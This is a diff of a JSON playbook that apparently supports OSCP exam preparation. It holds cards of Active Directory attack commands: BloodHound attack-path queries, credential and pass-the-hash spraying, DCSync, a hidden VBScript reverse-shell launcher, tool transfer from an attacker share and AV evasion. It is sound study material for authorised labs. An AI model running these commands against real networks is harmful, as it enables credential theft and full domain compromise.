+  "seeAlso": null
+ },
+ {
+  "id": "v4-ad-ref-bhqueries",
+  "phase": "AD Set: 4 Find next host",
+  "env": "either",
+  "title": "BloodHound queries — attack-path reference",
+  "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
+  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
+  "prereqs": [
+   {
+    "text": "A collected graph loaded into BloodHound (step 9)",
+    "need": "domain"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
+    "explanation": "Shortest path from any user to Domain Admins — the headline question"
+   },
+   {
+    "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
+    "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
+   }
+  ],
+  "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
+  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An attack path identified and recorded."
+   },
+   {
+    "set": "done_none",
+    "when": "Queries run against a current graph and no path exists yet."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
+    "explanation": "Kerberoastable user accounts, per the graph"
+   },
+   {
+    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
+    "explanation": "AS-REP roastable accounts"
+   },
+   {
+    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
+    "explanation": "Hosts with unconstrained delegation"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
+    "explanation": "Who can get an interactive session where — your lateral-movement map"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
+    "explanation": "Abusable ACL edges reachable through group membership"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "scope": "domain",
+  "kind": "reference",
+  "seeAlso": null,
+  "priority": 8
  },
  {
   "id": "v3-ad-newcred-loop",
@@ -19257,11 +19318,11 @@
   "description": "The 'New Cred Start' tab lands you here. Every credential — your given starting one AND every one you find later — runs the same short loop before you dig deeper: spray it, feed it to BloodHound, re-check the path to DA. Key point: an ordinary domain user reads MOST of the directory — users, groups, trusts and the ACLs on ordinary objects — but not reliably all of it. Attributes flagged confidential, objects inside restrictively-ACL'd OUs, and some security descriptors stay invisible to a low-privileged account, so an early graph is a partial map rather than the whole truth. Higher privileges improve more than sessions and local admins: they can also expose LAPS and GMSA password readability, confidential attributes and ACLs on protected objects, on top of the HasSession and AdminTo edges that genuinely do require local admin on each host. So re-collect after every privilege gain.",
   "commands": [
    {
-    "cmd": "nxc smb $SUBNET -u user -p 'password' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' --continue-on-success",
     "explanation": "Step 1. One account against every host in the subnet. (Pwn3d!) marks a host where this account is local admin"
    },
    {
-    "cmd": "nxc smb $SUBNET -u user -p 'password' --local-auth --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' --local-auth --continue-on-success",
     "explanation": "The SAME spray as a LOCAL account. A credential dumped from a host's SAM or LSA is almost always local, and the domain spray above will miss it entirely",
     "note": "A $SUBNET sweep reaches your whole assigned range; keep it to the hosts you were given."
    },
@@ -19350,7 +19411,7 @@
     "why": "the roast to run when the spray returns nothing"
    }
   ],
-  "priority": 7
+  "priority": 9
  },
  {
   "id": "v3-ad-8",
@@ -19449,7 +19510,7 @@
     "why": "the full Ligolo-ng reference, including teardown and troubleshooting"
    }
   ],
-  "priority": 8
+  "priority": 10
  },
  {
   "id": "v3-ad-9",
@@ -19584,7 +19645,8 @@
    "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
   },
   "install": "The chisel package is in Kali, but you also need a chisel binary built for the target's OS and architecture - collect both before exam day. sshuttle may need installing separately. chisel is NOT on this Kali: sudo apt install chisel (or the GitHub release, same binary for Kali and the Windows target). Ligolo-ng is installed and is the mentors' tool - use it first.",
-  "priority": 9
+  "priority": 11,
+  "seeAlso": null
  },
  {
   "id": "v4-ad-12-services",
@@ -19664,7 +19726,7 @@
   ],
   "links": [],
   "tools": [],
-  "priority": 10,
+  "priority": 12,
   "workflow": true,
   "alternatives": [
    {
@@ -19724,13 +19786,14 @@
   "links": [],
   "scope": "domain",
   "kind": "check",
-  "priority": 11,
+  "priority": 13,
   "alternatives": [
    {
     "cmd": "searchmap --xml scans/targeted-$IP.xml --format atlas -o scans/box.atlas.json",
     "explanation": "Before any domain trick: every version you saw across the set through searchmap and searchsploit, and default credentials on every login. On the exam the way in is a default or a known CVE far more often than an AD attack - be on point with this, not with the exotic cards"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v4-ad-13-reenum",
@@ -19778,7 +19841,8 @@
   "links": [],
   "scope": "domain",
   "kind": "check",
-  "priority": 12
+  "priority": 14,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-7",
@@ -19787,7 +19851,7 @@
   "description": "With credentials or hashes, move to other domain machines. PsExec = SYSTEM shell, WMI = stealthier, WinRM = cleanest. Try all three.",
   "commands": [
    {
-    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local",
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local",
     "explanation": "Spray the credential across the subnet first, so you execute against a host where it actually works. (Pwn3d!) marks local admin"
    },
    {
@@ -20020,7 +20084,8 @@
   "conditional": {
    "when": "you need a GUI - a GUI-only application, file browsing by eye, or a drive share to move files in and out"
   },
-  "priority": 2
+  "priority": 2,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-9b",
@@ -20147,7 +20212,7 @@
   ],
   "commands": [
    {
-    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u user -p 'password' -d domain.local --continue-on-success",
     "explanation": "Spray every credential you just dumped across the assigned hosts — \"(Pwn3d!)\" tells you where the next foothold is"
    },
    {
@@ -20292,7 +20357,8 @@
     "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    }
   ],
-  "priority": 1
+  "priority": 1,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-3",
@@ -20526,7 +20592,8 @@
     "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
    }
   ],
-  "priority": 3
+  "priority": 3,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-6",
@@ -20641,7 +20708,8 @@
   "conditional": {
    "when": "you hold an NT hash rather than a password - passing it and cracking it are different workflows, and this card is the first one"
   },
-  "priority": 4
+  "priority": 4,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-6b",
@@ -20743,7 +20811,8 @@
     "explanation": "Extract every hash from the saved hives, entirely offline on Kali"
    }
   ],
-  "priority": 5
+  "priority": 5,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-6a",
@@ -20858,7 +20927,8 @@
   "conditional": {
    "when": "you have at least one host where SMB signing is not required, and something on the network can be made to authenticate to you"
   },
-  "priority": 6
+  "priority": 6,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-10",
@@ -21078,7 +21148,8 @@
    "when": "BloodHound shows a ForceChangePassword edge (or GenericAll, which includes it) from a principal you control to the target user. Without that edge the reset is simply denied"
   },
   "scope": "domain",
-  "priority": 8
+  "priority": 8,
+  "seeAlso": null
  },
  {
   "id": "v3-adx-1",
@@ -21286,7 +21357,8 @@
     "explanation": "ACL enumeration from the host. Convert-SidToName turns the SID column into names you recognise"
    }
   ],
-  "priority": 10
+  "priority": 10,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-15c",
@@ -21496,7 +21568,8 @@
   },
   "scope": "domain",
   "priority": 12,
-  "install": "certipy-ad is installed; pywhisker.py is NOT - the certipy shadow auto line is the one to use."
+  "install": "certipy-ad is installed; pywhisker.py is NOT - the certipy shadow auto line is the one to use.",
+  "seeAlso": null
  },
  {
   "id": "v3-ad-15b",
@@ -21586,7 +21659,8 @@
    "when": "LAPS is deployed in the domain — computer objects carry a LAPS password attribute — and your principal has been delegated read access to it. BloodHound draws this as a ReadLAPSPassword edge"
   },
   "scope": "domain",
-  "priority": 13
+  "priority": 13,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-15a",
@@ -21672,7 +21746,8 @@
    "when": "the domain has legacy GPP policy XML left in SYSVOL. Modern domains built after the 2014 patch normally do not, so this is a quick check that is often a clean negative"
   },
   "scope": "domain",
-  "priority": 14
+  "priority": 14,
+  "seeAlso": null
  },
  {
   "id": "v3-adx-0",
@@ -21772,7 +21847,8 @@
    "when": "you hold an NT hash (or AES key) and NTLM authentication is blocked, or the next step needs a Kerberos ticket — delegation, S4U or a Kerberos-only service. If plain pass-the-hash already works, you do not need this"
   },
   "install": "Rubeus asktgt /rc4 /ptt does the same in one step but Rubeus is not on this box - bring it yourself or use the mimikatz sequence.",
-  "priority": 15
+  "priority": 15,
+  "seeAlso": null
  },
  {
   "id": "v4-ad-takeover",
@@ -21798,7 +21874,7 @@
     "explanation": "Step three: every hash in the domain - DCSync from Kali, nothing written on the DC. Administrator's NT hash and krbtgt both come out of this"
    },
    {
-    "cmd": "nxc smb $SUBNET -u Administrator -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Step four: the domain Administrator hash across the whole set. Every (Pwn3d!) is a host whose proof.txt you can now take"
    }
   ],
@@ -22081,7 +22157,8 @@
    "when": "you already hold the krbtgt NT hash (golden) or a service account's NT hash (silver) plus the domain SID. Without one of those hashes there is nothing to forge, so this card comes after DCSync, not before"
   },
   "scope": "domain",
-  "priority": 3
+  "priority": 3,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-16",
@@ -22158,12 +22235,13 @@
   ],
   "alternatives": [
    {
-    "cmd": "nxc smb $SUBNET -u Administrator -H '<HASH>' -d domain.local -x 'type C:\\Users\\Administrator\\Desktop\\proof.txt'",
+    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<HASH>' -d domain.local -x 'type C:\\Users\\Administrator\\Desktop\\proof.txt'",
     "explanation": "Sweep the whole range and print the proof file from every host that accepts the hash, as a checklist of what you still owe",
     "note": "10.10.10.0/24 is hardcoded — edit it to your real range. Use the output to find hosts you missed, but take the per-host screenshots individually: a sweep's combined output is weak evidence."
    }
   ],
-  "priority": 4
+  "priority": 4,
+  "seeAlso": null
  },
  {
   "id": "v3-adx-6",
@@ -22429,150 +22507,6 @@
   ]
  },
  {
-  "id": "v3-ade-3",
-  "phase": "Reference: AD Enumeration Tooling",
-  "env": "kali",
-  "title": "windapsearch — alternative LDAP enumerator",
-  "objective": "Reach the same LDAP information as step 7 through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
-  "description": "Demoted from the main workflow in V4: it duplicates what step 7 already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
-  "prereqs": [
-   {
-    "text": "Credential validated (main workflow step 4)",
-    "need": "cred"
-   },
-   {
-    "text": "windapsearch installed — see below"
-   }
-  ],
-  "install": "Not in stock Kali. Install before the exam: sudo apt install -y python3-ldap python3-dnspython && git clone https://github.com/ropnop/windapsearch ~/tools/windapsearch",
-  "commands": [
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users",
-    "explanation": "Members of the privileged groups, resolved recursively"
-   }
-  ],
-  "expected": "A list of accounts per privileged group, or an empty result for a group with no members beyond the defaults.",
-  "interpretation": "Cross-check against step 7 rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Privileged accounts enumerated and recorded."
-   },
-   {
-    "set": "na",
-    "when": "Step 7 already answered this — no need to run a third tool."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --da",
-    "explanation": "Domain Admins specifically"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --computers",
-    "explanation": "Computer accounts with OS detail"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --unconstrained-computers",
-    "explanation": "Hosts trusted for unconstrained delegation"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "windapsearch",
-    "url": "https://github.com/ropnop/windapsearch"
-   },
-   {
-    "label": "ldapdomaindump",
-    "url": "https://github.com/dirkjanm/ldapdomaindump"
-   }
-  ],
-  "guides": [
-   {
-    "label": "AD User Enumeration Guide",
-    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
-   },
-   {
-    "title": "windapsearch not found? Use nxc",
-    "text": "'windapsearch: command not found' means it isn't installed (it's not on stock Kali). Install it with command 1 during prep, or skip it — nxc ldap covers all of it and ships with Kali: --admin-count (privileged users), --users / --groups / --computers, --trusted-for-delegation (unconstrained), --password-not-required, --dc-list. The LDAP enumeration step also has raw ldapsearch equivalents."
-   }
-  ],
-  "scope": "domain",
-  "kind": "reference"
- },
- {
-  "id": "v4-ad-ref-bhqueries",
-  "phase": "Reference: AD Enumeration Tooling",
-  "env": "either",
-  "title": "BloodHound queries — attack-path reference",
-  "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
-  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
-  "prereqs": [
-   {
-    "text": "A collected graph loaded into BloodHound (step 9)",
-    "need": "domain"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
-    "explanation": "Shortest path from any user to Domain Admins — the headline question"
-   },
-   {
-    "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
-    "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
-   }
-  ],
-  "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
-  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "An attack path identified and recorded."
-   },
-   {
-    "set": "done_none",
-    "when": "Queries run against a current graph and no path exists yet."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
-    "explanation": "Kerberoastable user accounts, per the graph"
-   },
-   {
-    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
-    "explanation": "AS-REP roastable accounts"
-   },
-   {
-    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
-    "explanation": "Hosts with unconstrained delegation"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
-    "explanation": "Who can get an interactive session where — your lateral-movement map"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
-    "explanation": "Abusable ACL edges reachable through group membership"
-   }
-  ],
-  "tools": [],
-  "links": [],
-  "scope": "domain",
-  "kind": "reference"
- },
- {
   "id": "v3-ref-0",
   "phase": "Reference: File Transfers",
   "title": "Linux file transfers",
@@ -22762,7 +22696,8 @@
     "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\SharpHound.exe",
     "explanation": "Runs on the TARGET, inside an RDP session. SharpHound from the drive share"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-1a",
@@ -22820,7 +22755,8 @@
     "explanation": "Runs on the WINDOWS target. The PowerShell decode, which handles larger files more comfortably than echo does",
     "note": "Reads the base64 from a file as well, and handles a larger single operation than a pasted command line."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-1b",
@@ -22888,7 +22824,8 @@
     "explanation": "Runs on the TARGET. Print the file as base64 and copy it out of your terminal — no network transfer at all",
     "note": "Reading /etc/shadow needs root, and pasted base64 corrupts easily if anything wraps the lines."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-2",
@@ -23166,7 +23103,8 @@
     "note": "Needs a writable home directory, sshd running, and key authentication permitted. Useful for persistence, not a substitute for the TTY upgrade."
    }
   ],
-  "install": "rlwrap is not installed on a default Kali: sudo apt install rlwrap."
+  "install": "rlwrap is not installed on a default Kali: sudo apt install rlwrap.",
+  "seeAlso": null
  },
  {
   "id": "v3-shell-3",
@@ -23268,7 +23206,8 @@
     "explanation": "RDP session on 3389. Needs the user in Remote Desktop Users. /drive shares your ~/evil directory into the session, which is the easiest way to get tools across. For a hash, /pth instead of /p, which needs Restricted Admin",
     "note": "A GUI session, so it is slow over a tunnel, and it logs the user in interactively."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v8-ref-openbox",
@@ -23474,7 +23413,8 @@
     "cmd": "msfvenom -l encoders",
     "explanation": "List the encoders"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-shell-1",
@@ -23537,7 +23477,8 @@
     "explanation": "Lua, uncommon as a general interpreter",
     "note": "Needs the luasocket module, which is often not installed even where the lua binary is."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-shell-2",
@@ -23608,7 +23549,8 @@
     "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs && cscript C:\\Windows\\Temp\\run.vbs",
     "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pivot-0",
@@ -23844,7 +23786,8 @@
     "cmd": "proxychains4 evil-winrm -i 172.16.0.10 -u user -p 'password'",
     "explanation": "WinRM shell on an internal host through the proxy"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-3c",
@@ -23902,7 +23845,8 @@
     "explanation": "Same tunnel with no shell and backgrounded, once you know it works",
     "note": "Backgrounding hides the errors. Run it in the foreground once first, confirm the forward, then background it."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-3d",
@@ -23976,7 +23920,8 @@
     "explanation": "SSH ProxyJump: one command to reach an internal SSH host via the pivot, when you have SSH credentials on both hops",
     "note": "Needs credentials on both hops and SSH open on both. It forwards your SSH session only, not other tools."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-3e",
@@ -24034,7 +23979,8 @@
     "cmd": "socat TCP-LISTEN:3389,reuseaddr,fork TCP:172.16.0.10:3389",
     "explanation": "Relay RDP, then point xfreerdp at the relay. reuseaddr lets you restart it without waiting for the socket to clear"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-3f",
@@ -24101,7 +24047,8 @@
     "explanation": "CLEANUP: remove every portproxy rule on the host",
     "note": "Removes every rule including any that were already there before you arrived."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-4",
@@ -24196,7 +24143,8 @@
     "cmd": "hashcat -m 5600 hashes.txt /usr/share/wordlists/rockyou.txt",
     "explanation": "NetNTLMv2 (mode 5600) — a Responder or relay capture, not a hash you can pass"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-4a",
@@ -24280,7 +24228,8 @@
     "note": "One password across many accounts is a spray, so check the lockout policy first. Watch out that sed appends to every line including a trailing blank one."
    }
   ],
-  "install": "username-anarchy is not in a stock Kali install: git clone https://github.com/urbanadventurer/username-anarchy and run it from the clone directory."
+  "install": "username-anarchy is not in a stock Kali install: git clone https://github.com/urbanadventurer/username-anarchy and run it from the clone directory.",
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-0",
@@ -24386,7 +24335,8 @@
     "cmd": "echo 'LM=32hex(uppercase) | NTLM=32hex | NTLMv2=username::domain:challenge:hash | Kerberos=$krb5tgs$ or $krb5asrep$'",
     "explanation": "Windows and AD hash shapes, for recognising a capture by its format"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-1",
@@ -24448,7 +24398,8 @@
     "explanation": "bcrypt (mode 3200) — $2a$ / $2b$ / $2y$, common in web applications and WordPress",
     "note": "bcrypt has a deliberately high work factor. Expect a very low hash rate without a GPU, so budget one straight wordlist pass and nothing more."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-2",
@@ -24515,7 +24466,8 @@
     "explanation": "Stacked rules on an NTLM hash — two rule files, so the candidate count is the product of both",
     "note": "Stacking is for the fast modes. On a Kerberos or NetNTLMv2 hash it is far slower per candidate than on raw NTLM."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-3",
@@ -24593,7 +24545,8 @@
     "explanation": "Step 5: John with its full rule set on a combined list — the most expensive option, and the point at which to ask whether this hash is meant to be cracked",
     "note": "If step 5 is where you are, consider that the intended path may be pass-the-hash or a credential from somewhere else entirely."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-files",
@@ -24652,7 +24605,8 @@
     "explanation": "Linux shadow, once you are root: merge passwd and shadow so john can see the username alongside the hash",
     "note": "Reading /etc/shadow needs root on the target. Copy both files back to Kali and run unshadow there."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-pwd-4",
@@ -24726,7 +24680,8 @@
     "cmd": "medusa -h $IP -u admin -P passwords.txt -M ssh -t 4",
     "explanation": "Medusa, which sometimes handles a protocol more gracefully than hydra does"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-5",
@@ -24784,7 +24739,8 @@
     "explanation": "Runs on KALI. Serves the script or binary the target downloads"
    }
   ],
-  "install": "mcs (the C# compiler) is not present on a stock Kali: sudo apt install mono-devel."
+  "install": "mcs (the C# compiler) is not present on a stock Kali: sudo apt install mono-devel.",
+  "seeAlso": null
  },
  {
   "id": "v3-ref-5a",
@@ -24843,7 +24799,8 @@
     "explanation": "Fetch a bypass over HTTPS, accepting your self-signed certificate",
     "note": "The certificate callback line is what stops a self-signed HTTPS server from failing the download; it has nothing to do with AMSI."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-av-0",
@@ -24908,7 +24865,8 @@
     "explanation": "InstallUtil running a .NET assembly through the installer uninstall path",
     "note": "The hardcoded Framework64 v4.0.30319 path does not exist on every host — check the directory before relying on it."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-av-1",
@@ -24972,7 +24930,8 @@
     "explanation": "Give a copy of cmd.exe an allowed name in an allowed path",
     "note": "Defeats a name or path rule only. A publisher or hash rule is unaffected."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-av-2",
@@ -25038,7 +24997,8 @@
     "cmd": "x86_64-w64-mingw32-gcc -o shell.exe shell.c -lws2_32 -s",
     "explanation": "Compile your own binary from C with the symbols stripped, so there is no published signature to match"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-av-3",
@@ -25096,7 +25056,8 @@
     "explanation": "Meterpreter only: spawn a hidden notepad and migrate into it, which is the usual way to get off a dying process",
     "note": "Same restriction."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-7a",
@@ -25186,7 +25147,8 @@
     "explanation": "Brute forces every common extension in turn against a common-word list - finds files a directory-only wordlist never asks for",
     "note": "Many sequential gobuster runs. Start it in another terminal; do not sit and watch it."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-7b",
@@ -25252,7 +25214,8 @@
     "explanation": "Strategy: keep the AD set manual and save the allowance for a stubborn standalone",
     "note": "A preference in this card's framing rather than a rule I can confirm. The official restriction is one machine of your choosing; check the exam guide for any further wording about the AD set."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-7c",
@@ -25318,7 +25281,8 @@
     "explanation": "Files a screenshot into the right machine's directory straight away",
     "note": "screenshot.png is a placeholder for whatever your screenshot tool actually wrote. Sorting screenshots after the exam is how evidence goes missing."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-7d",
@@ -25379,7 +25343,8 @@
     "explanation": "Archive the PDF for submission. Confirm the required archive format, filename convention and deadline in the current exam guide and your control panel",
     "note": "OSCP-OS-XXXXX is a placeholder for your own OS number."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-strat-0",
@@ -25457,7 +25422,8 @@
     "explanation": "Searches user profiles for config and data files that carry credentials, with AppData filtered out to cut the noise",
     "note": "cmd.exe syntax. 2>nul suppresses the access-denied lines, so a short result may mean denied rather than absent."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-strat-1",
@@ -25534,7 +25500,8 @@
     "explanation": "Enumerate and download readable shares on every host - scripts, configs and backups are where passwords sit",
     "note": "<IP> is a placeholder here. Download into an empty directory and treat the files as untrusted."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-strat-2",
@@ -25610,7 +25577,8 @@
     "cmd": "RULE 6: Sleep if you need to. 3-4 hours of sleep > 3-4 hours of staring at screens.",
     "explanation": "Rule 6: sleep is a scoring decision, not a comfort one"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-6",
@@ -25679,7 +25647,8 @@
     "explanation": "Select a Meterpreter payload",
     "note": "Unambiguously the restricted use. From here on, this machine is the one machine, under any reading of the rule."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-7",
@@ -25735,7 +25704,8 @@
     "explanation": "Forward a single port from an internal host to your machine",
     "note": "The address and ports are examples. Same caution: a forward through this session ties that work to Metasploit."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-8",
@@ -25801,7 +25771,8 @@
     "cmd": "flameshot gui",
     "explanation": "Take screenshots during the exam, not during the report phase - after a revert the access and the flag are gone"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ref-9",
@@ -25868,7 +25839,8 @@
     "explanation": "Archive the finished PDF and record a checksum of what you uploaded",
     "note": "Confirm the required archive format, filename convention and submission deadline in the current exam guide. OSCP-OS-XXXXX is a placeholder for your OS number."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-rpt-0",
@@ -25922,7 +25894,8 @@
   "kind": "reference",
   "objective": "Write each machine up so a grader can reproduce the compromise from your text alone, because that reproducibility is what is actually being scored.",
   "env": "kali",
-  "interpretation": "Write for someone who has the machine but not your memory. That means the exact commands with their output, not a summary of them; the exact exploit or issue you used, identified well enough to find again; and any modification you made to public code, with the changed lines shown, because an unmodified public exploit rarely runs as-is and the grader cannot guess what you changed. Keep the sections in the same order for every machine so nothing is quietly missing - a walkthrough with no privilege-escalation section reads as an unfinished machine even when you owned it. The proof section is where points are lost rather than earned: the flag, whoami, hostname and the host's IP in one screenshot, legible in the exported PDF. Remediation is required and is cheap: one concrete sentence per issue is enough, and it should name the fix rather than the vulnerability. Filling these sections in as you go, from your terminal log, is the difference between assembly and reconstruction."
+  "interpretation": "Write for someone who has the machine but not your memory. That means the exact commands with their output, not a summary of them; the exact exploit or issue you used, identified well enough to find again; and any modification you made to public code, with the changed lines shown, because an unmodified public exploit rarely runs as-is and the grader cannot guess what you changed. Keep the sections in the same order for every machine so nothing is quietly missing - a walkthrough with no privilege-escalation section reads as an unfinished machine even when you owned it. The proof section is where points are lost rather than earned: the flag, whoami, hostname and the host's IP in one screenshot, legible in the exported PDF. Remediation is required and is cheap: one concrete sentence per issue is enough, and it should name the fix rather than the vulnerability. Filling these sections in as you go, from your terminal log, is the difference between assembly and reconstruction.",
+  "seeAlso": null
  },
  {
   "id": "v3-rpt-1",
@@ -25983,7 +25956,8 @@
     "explanation": "Wrong submission format",
     "note": "Verify the current required format, filename convention and deadline in the official exam guide and your exam control panel."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v4-tool-nxc-plus",
@@ -26366,7 +26340,8 @@
    "webrecon",
    "lfirecon",
    "markprobe"
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v4-tool-markkit",
@@ -26443,7 +26418,8 @@
    "marktunnel",
    "markpeas",
    "markreport"
-  ]
+  ],
+  "seeAlso": null
  },
  {
